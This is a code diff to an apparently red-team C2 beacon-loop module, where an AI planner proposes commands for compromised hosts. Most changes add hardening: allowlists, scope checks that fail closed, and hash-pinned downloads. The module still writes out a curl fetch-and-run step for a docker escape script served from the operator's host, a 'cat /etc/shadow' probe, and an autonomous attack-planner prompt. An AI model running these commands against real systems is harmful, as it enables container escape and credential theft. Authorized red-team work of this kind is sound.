@@ -20,7 +20,9 @@ viewer shows the full autonomous timeline.
 
 from __future__ import annotations
 
+import hashlib
 import json
+import math
 import re
 import shlex
 import socket
@@ -89,9 +91,29 @@ DOCKER_ESCAPE_FLAG = "beacon_docker_escape"
 ESCAPE_SCRIPT_NAME = "docker_escape.sh"
 ESCAPE_SCRIPT_SOURCE = Path(__file__).resolve().parent.parent / "scripts" / ESCAPE_SCRIPT_NAME
 ESCAPE_REMOTE_PATH = "/tmp/.lz_esc.sh"
-ESCAPE_RUN_COMMAND = "sh /tmp/.lz_esc.sh"
+ESCAPE_REMOTE_PREFIX = "/tmp/.lz_"
+ESCAPE_RUN_TEMPLATE = "sh {path}"
+ESCAPE_RUN_COMMAND = ESCAPE_RUN_TEMPLATE.format(path=ESCAPE_REMOTE_PATH)
+ESCAPE_VERIFY_TEMPLATE = "sha256sum {path}"
 ESCAPE_PROOF_TOKEN = "lz_escaped"
-ESCAPE_FETCH_TMPL = "curl -sk https://{lhost}:{c2_port}/s/{script} -o {path}"
+ESCAPE_FETCH_TMPL = (
+    "curl -fsS --proto =https --tlsv1.2 https://{lhost}:{c2_port}/s/{script}?sha256={sha} -o {path}"
+)
+_ESCAPE_FETCH_RE = re.compile(
+    r"^curl -fsS --proto =https --tlsv1\.2 https://[^\s/]+/s/docker_escape\.sh\?sha256=[0-9a-f]{64} "
+    r"-o /tmp/\.lz_[0-9a-f]{16}\.sh$"
+)
+_ESCAPE_VERIFY_RE = re.compile(r"^sha256sum /tmp/\.lz_[0-9a-f]{16}\.sh$")
+_ESCAPE_RUN_RE = re.compile(r"^sh /tmp/\.lz_[0-9a-f]{16}\.sh$")
+ALLOWED_SHELL_PROBES = frozenset(
+    {
+        *SHELL_PROBES_LINUX,
+        *SHELL_PROBES_WINDOWS,
+        "cat /etc/shadow",
+        DOCKER_SOCK_PROBE,
+        DOCKER_CAPS_PROBE,
+    }
+)
 
 _KILLCHAIN_PHASE_BY_PREFIX = {
     "exfil:": "exfil",
@@ -139,6 +161,7 @@ _PASSWD_EVIDENCE_RE = re.compile(r"(?m)^[A-Za-z0-9_.-]+:[^:\n]*:\d+:\d+")
 _LISTING_EVIDENCE_RE = re.compile(r"(?m)^[d-][rwx-]{9}\s")
 _ID_EVIDENCE_RE = re.compile(r"\buid=\d+")
 _HOSTNAME_RE = re.compile(r"^[A-Za-z0-9][A-Za-z0-9._-]{0,252}$")
+_NET_USER_EVIDENCE_RE = re.compile(r"(?im)^\s*(?:user accounts for\\|[-]{2,}\s*$)")
 
 
 def _wire_command(command: str, platform: str = "") -> str:
@@ -237,6 +260,11 @@ class BeaconLoopConfig:
     pivot_mode: str = "reverse"
     command_pause_s: float = 0.0
 
+    def __post_init__(self) -> None:
+        interval = float(self.round_interval_s)
+        if not math.isfinite(interval) or interval < 0.0 or interval > MAX_ROUND_INTERVAL_S:
+            raise ValueError(f"round_interval_s must be within 0..{MAX_ROUND_INTERVAL_S} seconds")
+
 
 @dataclass
 class BeaconLoopReport:
@@ -260,6 +288,17 @@ class BeaconLoopReport:
     verdict: str = "aborted"
     notes: list[str] = field(default_factory=list)
     evidence: list[dict[str, Any]] = field(default_factory=list)
+
+
+def _quarantine_corrupt(path: Path) -> Path | None:
+    """Move a corrupt JSON artefact aside so writers can self-heal."""
+    stamp = datetime.now(UTC).strftime("%Y%m%d_%H%M%S_%f")
+    target = path.with_name(f"{path.name}.corrupt.{stamp}")
+    try:
+        path.replace(target)
+        return target
+    except OSError:
+        return None
 
 
 def queue_beacon_command(
@@ -286,19 +325,24 @@ def queue_beacon_command(
         return False
     queue_path = sessions_dir / f"cmd_{safe_id}.json"
     try:
-        from core.atomic_store import file_lock
+        from core.atomic_store import file_lock, write_text_atomic
 
         with file_lock(queue_path):
             queued: list[Any] = []
             if queue_path.is_file():
-                loaded = json.loads(queue_path.read_text(encoding="utf-8") or "[]")
+                try:
+                    loaded = json.loads(queue_path.read_text(encoding="utf-8") or "[]")
+                except ValueError:
+                    _quarantine_corrupt(queue_path)
+                    loaded = []
                 if isinstance(loaded, list):
                     queued = loaded
+                elif queue_path.exists():
+                    _quarantine_corrupt(queue_path)
             if dedupe and command in queued:
                 return True
             queued.append(command)
-            queue_path.parent.mkdir(parents=True, exist_ok=True)
-            queue_path.write_text(json.dumps(queued), encoding="utf-8")
+            write_text_atomic(queue_path, json.dumps(queued))
         return True
     except (OSError, ValueError):
         return False
@@ -364,7 +408,7 @@ def _evidence_predicate(command: str, output: str) -> tuple[str, bool]:
             for token in ("ipv4", "ip address", "inet ", "adapter", "media state", "default gateway")
         )
     if lowered.startswith("net user"):
-        return "accounts", any(token in output_lower for token in ("user accounts", "----", "\\\\"))
+        return "accounts", bool(_NET_USER_EVIDENCE_RE.search(output))
     if lowered.startswith(
         ("bof:", "blister:", "persist:", "escalatelin:", "discover:", "netconfig:", "softenum:", "portscan:", "socks:")
     ):
@@ -448,7 +492,10 @@ def load_plan_ledger(client_id: str, sessions_dir: Path = REPORT_DIR) -> list[st
     path = plan_ledger_path(client_id, sessions_dir)
     try:
         data = json.loads(path.read_text(encoding="utf-8") or "{}")
-    except (OSError, ValueError):
+    except ValueError:
+        _quarantine_corrupt(path)
+        return []
+    except OSError:
         return []
     queued = data.get("queued") if isinstance(data, dict) else None
     return [str(item) for item in queued] if isinstance(queued, list) else []
@@ -464,13 +511,10 @@ def save_plan_ledger(client_id: str, queued: list[str], sessions_dir: Path = REP
     """
     path = plan_ledger_path(client_id, sessions_dir)
     try:
-        from core.atomic_store import file_lock
+        from core.atomic_store import file_lock, write_text_atomic
 
-        path.parent.mkdir(parents=True, exist_ok=True)
         with file_lock(path):
-            tmp = path.with_suffix(".json.tmp")
-            tmp.write_text(json.dumps({"queued": list(queued)}), encoding="utf-8")
-            tmp.replace(path)
+            write_text_atomic(path, json.dumps({"queued": list(queued)}))
     except (OSError, ValueError):
         return
 
@@ -593,6 +637,11 @@ def _platform_for(sessions_dir: Path, records: list[dict], client_id: str = "") 
 def _validate_candidate(raw: object) -> str | None:
     """Validate one planner-proposed command against the loop policy.
 
+    Only known capability prefixes, the exact allowlisted shell probes
+    from :data:`ALLOWED_SHELL_PROBES`, and the generated docker-escape
+    fetch/verify/run commands are accepted. Arbitrary executables such as
+    ``chmod``, ``curl`` or ``/bin/sh`` are refused.
+
     Args:
         raw: Candidate command string.
 
@@ -610,7 +659,9 @@ def _validate_candidate(raw: object) -> str | None:
         return command
     if _SHELL_FORBIDDEN_RE.search(command):
         return None
-    if command.split(" ")[0].isalnum() or command.split(" ")[0] in ("/bin/sh", "/bin/bash"):
+    if command in ALLOWED_SHELL_PROBES:
+        return command
+    if _ESCAPE_FETCH_RE.fullmatch(command) or _ESCAPE_VERIFY_RE.fullmatch(command) or _ESCAPE_RUN_RE.fullmatch(command):
         return command
     return None
 
@@ -692,28 +743,42 @@ def _scope_predicate() -> Callable[[str], bool]:
     """Return an in-scope predicate for discovered peers.
 
     Reads the payload scope and enforcement mode through the shared scope
-    guard. Any error fails open to allowing the peer; the caller still
-    excludes the beacon and operator addresses.
+    guard. Scope resolution fails closed: an unreadable payload, an empty
+    scope under enforcement, or a matcher exception denies the peer.
 
     Returns:
         Predicate returning True for an authorized IPv4 literal.
     """
 
-    def _allow(_ip: str) -> bool:
-        return True
+    def _deny(_ip: str) -> bool:
+        return False
 
     try:
         from core.config import load_payload
-        from core.scope_guard import ScopeMode, normalize_scope, target_in_scope
+        from core.scope_guard import ScopeMode, normalize_scope, target_in_deny, target_in_scope
 
         payload = load_payload() or {}
-        entries = normalize_scope(payload.get("scope"))
         mode = ScopeMode.from_value(payload.get("scope_enforcement"))
-        if mode is ScopeMode.OFF or not entries:
-            return _allow
-        return lambda ip: target_in_scope(ip, entries)
+        if mode is ScopeMode.OFF:
+            return lambda _ip: True
+        entries = normalize_scope(payload.get("scope"))
+        deny = normalize_scope(payload.get("scope_deny"))
+        if not entries and not deny:
+            return _deny
+
+        def _allowed(ip: str) -> bool:
+            try:
+                if deny and target_in_deny(ip, deny):
+                    return False
+                if not entries:
+                    return False
+                return bool(target_in_scope(ip, entries))
+            except Exception:
+                return False
+
+        return _allowed
     except Exception:
-        return _allow
+        return _deny
 
 
 def _beacon_self_hosts(records: list[dict], client_id: str = "") -> set[str]:
@@ -939,6 +1004,14 @@ def _delivery_endpoint(sessions_dir: Path | None) -> tuple[str, str]:
         return "127.0.0.1", "4444"
 
 
+def _escape_script_text() -> str | None:
+    """Read the bundled escape script text, or None when unavailable."""
+    try:
+        return ESCAPE_SCRIPT_SOURCE.read_text(encoding="utf-8") if ESCAPE_SCRIPT_SOURCE.is_file() else None
+    except OSError:
+        return None
+
+
 def _stage_escape_script(sessions_dir: Path | None) -> bool:
     """Stage the escape script where the C2 ``/s/`` endpoint serves it.
 
@@ -954,15 +1027,23 @@ def _stage_escape_script(sessions_dir: Path | None) -> bool:
     """
     target = (sessions_dir or REPORT_DIR) / ESCAPE_SCRIPT_NAME
     try:
-        if not ESCAPE_SCRIPT_SOURCE.is_file():
+        source_text = _escape_script_text()
+        if source_text is None:
             return False
-        source_text = ESCAPE_SCRIPT_SOURCE.read_text(encoding="utf-8")
         if target.is_file() and target.read_text(encoding="utf-8") == source_text:
             return True
-        target.write_text(source_text, encoding="utf-8")
+        from core.atomic_store import write_text_atomic
+
+        write_text_atomic(target, source_text)
         return target.is_file()
-    except OSError:
+    except (OSError, ValueError):
         return False
+
+
+def _escape_script_digest() -> str:
+    """Return the SHA-256 hex digest of the bundled escape script."""
+    text = _escape_script_text() or ""
+    return hashlib.sha256(text.encode("utf-8")).hexdigest()
 
 
 def docker_escape_plan(
@@ -975,10 +1056,10 @@ def docker_escape_plan(
 
     Round 1 queues the read-only socket/capability probes. When the
     history shows a live ``docker.sock``, the next round stages the
-    escape script through the C2 ``/s/`` endpoint and runs it: a
-    privileged helper container with the host rootfs mounted at
-    ``/host`` copies ``/etc/shadow`` into the shared ``/tmp``. A probe
-    answered without a socket ends the phase.
+    escape script through the C2 ``/s/`` endpoint over verified TLS,
+    pins its SHA-256 in the fetch URL and checks the downloaded file
+    digest before executing it. A probe answered without a socket ends
+    the phase.
 
     Args:
         goal: Natural-language operator goal.
@@ -1004,15 +1085,30 @@ def docker_escape_plan(
         return [c for c in (_validate_candidate(p) for p in plan) if c]
     if "srwx" not in sock_answer:
         return []
-    if ESCAPE_RUN_COMMAND in answers:
+    digest = _escape_script_digest()
+    remote_path = f"{ESCAPE_REMOTE_PREFIX}{digest[:16]}.sh"
+    run_command = ESCAPE_RUN_TEMPLATE.format(path=remote_path)
+    if run_command in answers:
         return []
     if not _stage_escape_script(sessions_dir):
         return []
     lhost, c2_port = _delivery_endpoint(sessions_dir)
-    fetch = ESCAPE_FETCH_TMPL.format(lhost=lhost, c2_port=c2_port, script=ESCAPE_SCRIPT_NAME, path=ESCAPE_REMOTE_PATH)
+    fetch = ESCAPE_FETCH_TMPL.format(
+        lhost=lhost,
+        c2_port=c2_port,
+        script=ESCAPE_SCRIPT_NAME,
+        sha=digest,
+        path=remote_path,
+    )
+    verify = ESCAPE_VERIFY_TEMPLATE.format(path=remote_path)
     if fetch not in answers:
         plan.append(fetch)
-    plan.append(ESCAPE_RUN_COMMAND)
+    elif verify not in answers:
+        plan.append(verify)
+    elif digest in answers[verify].lower():
+        plan.append(run_command)
+    else:
+        return []
     return [c for c in (_validate_candidate(p) for p in plan) if c]
 
 
@@ -1069,17 +1165,19 @@ def heuristic_plan(
             break
         if len(plan) >= MAX_COMMANDS_PER_ROUND:
             break
-    escape_commands = docker_escape_plan(goal, platform, records, sessions_dir=sessions_dir)
-    for command in escape_commands:
-        if command not in plan:
-            plan.append(command)
+    base_plan = [c for c in (_validate_candidate(p) for p in plan) if c]
+    extras: list[str] = []
+    for command in docker_escape_plan(goal, platform, records, sessions_dir=sessions_dir):
+        if command not in base_plan and command not in extras:
+            extras.append(command)
     if include_lateral:
-        lateral_commands = lateral_plan(goal, records, sessions_dir=sessions_dir, client_id=client_id)
-        for command in lateral_commands:
-            if command not in plan:
-                plan.append(command)
-    validated = [c for c in (_validate_candidate(p) for p in plan[:MAX_COMMANDS_PER_ROUND]) if c]
-    return validated
+        for command in lateral_plan(goal, records, sessions_dir=sessions_dir, client_id=client_id):
+            if command not in base_plan and command not in extras:
+                extras.append(command)
+    extras = extras[:MAX_COMMANDS_PER_ROUND]
+    room = max(0, MAX_COMMANDS_PER_ROUND - len(extras))
+    combined = base_plan[:room] + extras
+    return combined
 
 
 _LLM_PLAN_PROMPT = """You are the autonomous planner of the LazyOwn red team C2.
@@ -1158,8 +1256,9 @@ def filter_authorized(
     Every command the beacon loop intends to queue is treated like a chain
     step: the caller supplies a ``(command) -> refusal`` callback (scope,
     guard, opsec). A non-empty refusal drops the command; a callback that
-    raises fails closed. Without a callback the plan is returned unchanged
-    so callers that have no policy keep their behaviour.
+    raises fails closed. A missing callback fails closed as well; callers
+    that intentionally want an open plan must pass an explicit allow-all
+    callback (with ``scope_enforcement: off`` for scope-governed surfaces).
 
     Args:
         plan: Candidate commands from the LLM or heuristic planner.
@@ -1170,7 +1269,7 @@ def filter_authorized(
         ``(command, reason)`` pairs for logging and the run report.
     """
     if authorize is None:
-        return list(plan), []
+        return [], [(command, "authorization unavailable: no policy configured") for command in plan]
     approved: list[str] = []
     refusals: list[tuple[str, str]] = []
     for command in plan:
@@ -1239,6 +1338,16 @@ def _queue_mrhyde_once(
     log("[beacon_loop] mrhyde campaign hider queued (orchestrator.mrhyde.enabled)")
 
 
+def _default_beacon_authorizer(command: str) -> str:
+    """Fail-closed scope authorizer used when no callback is supplied."""
+    try:
+        from core.command_scope import payload_scope_refusal
+
+        return payload_scope_refusal(command)
+    except Exception as exc:
+        return f"scope check unavailable: {exc}"[:300]
+
+
 def run_beacon_loop(
     config: BeaconLoopConfig,
     log: Callable[[str], None] = print,
@@ -1278,6 +1387,8 @@ def run_beacon_loop(
     """
     safe_id = sanitize_client_id(config.client_id)
     report = BeaconLoopReport(client_id=safe_id, goal=config.goal)
+    if authorize is None:
+        authorize = _default_beacon_authorizer
     if not safe_id:
         report.notes.append("invalid beacon client id")
         return report
@@ -1533,7 +1644,10 @@ def write_report(report: BeaconLoopReport, sessions_dir: Path = REPORT_DIR) -> P
     stamp = datetime.now(UTC).strftime("%Y%m%d_%H%M%S")
     path = sessions_dir / f"beacon_loop_{report.client_id}_{stamp}.json"
     try:
-        path.write_text(
+        from core.atomic_store import write_text_atomic
+
+        write_text_atomic(
+            path,
             json.dumps(
                 {
                     "client_id": report.client_id,
@@ -1548,10 +1662,9 @@ def write_report(report: BeaconLoopReport, sessions_dir: Path = REPORT_DIR) -> P
                 },
                 indent=2,
             ),
-            encoding="utf-8",
         )
         return path
-    except OSError:
+    except (OSError, ValueError):
         return None
 
 
